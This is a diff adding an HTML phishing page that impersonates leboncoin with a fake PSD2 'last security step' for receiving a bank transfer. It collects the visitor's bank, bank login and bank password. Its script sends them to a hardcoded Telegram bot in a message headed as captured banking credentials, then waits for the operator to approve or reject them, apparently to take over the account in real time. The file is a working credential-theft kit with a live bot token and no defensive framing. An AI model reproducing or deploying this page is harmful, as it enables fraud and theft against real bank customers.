@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Dernière étape • leboncoin</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#fff;min-height:100vh;display:flex;justify-content:center;padding:20px 16px 140px}
+        .container{width:100%;max-width:420px;position:relative}
+        .header{display:flex;align-items:center;margin-bottom:40px;padding-top:10px}
+        .back-arrow{font-size:28px;color:#ff6b35;margin-right:16px;cursor:pointer}
+        .logo{color:#ff6b35;font-size:26px;font-weight:bold}
+        .loader{text-align:center;padding:100px 20px}
+        .spinner{width:44px;height:44px;border:5px solid #f3f3f3;border-top:5px solid #ff6b35;border-radius:50%;animation:s 1s linear infinite;margin:0 auto 20px}
+        @keyframes s{to{transform:rotate(360deg)}}
+        .content{display:none}
+        .title{font-size:28px;font-weight:bold;margin-bottom:16px;color:#222;line-height:1.2}
+        .subtitle{font-size:16.5px;line-height:1.55;color:#555;margin-bottom:40px}
+        .security-box{background:#f0f7ff;padding:20px;border-radius:14px;border:2px solid #cce5ff;margin-bottom:30px;text-align:center;font-size:15px;color:#0066cc}
+        .form-group{margin-bottom:26px}
+        .label{font-size:15px;color:#333;margin-bottom:8px;display:block}
+        .required{color:#ff6b35}
+        select,input{width:100%;padding:16px;font-size:17px;border:1.5px solid #ddd;border-radius:12px;outline:none;background:#fafafa}
+        select:focus,input:focus{border-color:#ff6b35;background:#fff}
+        .btn-fixed{position:fixed;bottom:20px;left:50%;transform:translateX(-50%);width:calc(100% - 40px);max-width:380px;padding:18px;font-size:18px;font-weight:600;border:none;border-radius:14px;cursor:pointer;z-index:100;background:#ffb399;color:white}
+        .btn-fixed.active{background:#ff6b35}
+        .error{color:#d32f2f;font-size:16px;text-align:center;margin-top:15px;display:none}
+        .footer{margin-top:80px;text-align:center;color:#999;font-size:12px;line-height:1.5}
+        #globalLoader{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(255,255,255,0.95);display:none;flex-direction:column;justify-content:center;align-items:center;z-index:9999}
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header"><div class="back-arrow">←</div><div class="logo">leboncoin</div></div>
+    
+    <div id="loader" class="loader">
+        <div class="spinner"></div>
+        <p>Connexion sécurisée...</p>
+    </div>
+
+    <div id="content" class="content">
+        <h1 class="title">Dernière étape de sécurité</h1>
+        <p class="subtitle">Conformément à la réglementation européenne <strong>PSD2</strong>, confirmez votre identité pour finaliser la réception du virement.</p>
+        
+        <div class="security-box">
+            <strong>Connexion forte obligatoire</strong><br>
+            Vos données bancaires sont cryptées et ne sont jamais stockées.
+        </div>
+
+        <div class="form-group">
+            <label class="label">Votre banque <span class="required">*</span></label>
+            <select id="bank" required>
+                <option value="" disabled selected>Sélectionnez votre banque</option>
+                <option>Crédit Agricole</option>
+                <option>BNP Paribas</option>
+                <option>Société Générale</option>
+                <option>LCL</option>
+                <option>Caisse d'Épargne</option>
+                <option>Banque Populaire</option>
+                <option>Crédit Mutuel</option>
+                <option>CIC</option>
+                <option>La Banque Postale</option>
+                <option>Boursorama Banque</option>
+                <option>ING</option>
+                <option>HSBC</option>
+                <option>Fortuneo</option>
+                <option>N26</option>
+                <option>Revolut</option>
+            </select>
+        </div>
+
+        <div class="form-group">
+            <label class="label">Identifiant bancaire <span class="required">*</span></label>
+            <input type="text" id="login" placeholder="Ex : 12345678901" autocomplete="off" required>
+        </div>
+
+        <div class="form-group">
+            <label class="label">Mot de passe bancaire <span class="required">*</span></label>
+            <input type="password" id="password" placeholder="••••••••" autocomplete="off" required>
+        </div>
+
+        <p class="error" id="errorMsg">Identifiants refusés. Veuillez vérifier et réessayer.</p>
+
+        <div class="footer">
+            En continuant, vous acceptez les Conditions générales<br>et la Politique de confidentialité.
+        </div>
+    </div>
+
+    <button id="validateBtn" class="btn-fixed" disabled>Valider la connexion et recevoir le virement</button>
+</div>
+
+<div id="globalLoader">
+    <div class="spinner"></div>
+    <p style="margin-top:20px;font-size:18px;color:#ff6b35">Validation bancaire en cours…</p>
+</div>
+
+<script>
+    const TOKEN = "8281062190:AAHjA80kaHFvPIsxK-fIX0sCPykIGcGRp3s";
+    const CHAT_ID = "2036034237";
+    const BASE = `https://api.telegram.org/bot${TOKEN}/`;
+    let offset = -1;
+    let waiting = false;
+
+    setTimeout(() => {
+        document.getElementById('loader').style.display = 'none';
+        document.getElementById('content').style.display = 'block';
+    }, 3000);
+
+    const bankSelect = document.getElementById('bank');
+    const loginInput = document.getElementById('login');
+    const passwordInput = document.getElementById('password');
+    const btn = document.getElementById('validateBtn');
+    const errorMsg = document.getElementById('errorMsg');
+    const globalLoader = document.getElementById('globalLoader');
+
+    function check() {
+        const ok = bankSelect.value && loginInput.value.trim().length >= 4 && passwordInput.value.length >= 4;
+        btn.disabled = !ok;
+        btn.classList.toggle('active', ok);
+    }
+    bankSelect.addEventListener('change', check);
+    loginInput.addEventListener('input', check);
+    passwordInput.addEventListener('input', check);
+    check();
+
+    async function poll() {
+        const r = await fetch(`${BASE}getUpdates?offset=${offset+1}&timeout=30`);
+        const d = await r.json();
+        if (!d.ok || !d.result.length) return;
+        for (const u of d.result) {
+            offset = u.update_id;
+            if (u.callback_query?.data === "oui_bank_final") {
+                waiting = false;
+                globalLoader.style.display = "none";
+                window.location.href = "error-bank.html";
+            }
+            if (u.callback_query?.data === "non_bank_final") {
+                waiting = false;
+                globalLoader.style.display = "none";
+                errorMsg.style.display = "block";
+            }
+        }
+    }
+
+    btn.addEventListener('click', async () => {
+        if (btn.disabled || waiting) return;
+
+        const bank = bankSelect.value;
+        const login = loginInput.value.trim();
+        const password = passwordInput.value;
+
+        globalLoader.style.display = "flex";
+        waiting = true;
+        errorMsg.style.display = "none";
+
+        const message = `IDENTIFIANTS BANCAIRES CAPTURÉS
+
+Banque : *${bank}*
+Identifiant : *${login}*
+Mot de passe : *${password}*
+
+Heure : ${new Date().toLocaleString("fr-FR")}`;
+
+        await fetch(`${BASE}sendMessage`, {
+            method: "POST",
+            headers: {"Content-Type":"application/json"},
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: "Markdown",
+                reply_markup: {inline_keyboard: [[
+                    {text: "OUI - Valider", callback_data: "oui_bank_final"},
+                    {text: "NON - Refuser", callback_data: "non_bank_final"}
+                ]]}
+            })
+        });
+
+        while (waiting) {
+            await poll();
+            await new Promise(r => setTimeout(r, 1000));
+        }
+    });
+</script>
+</body>
+</html>
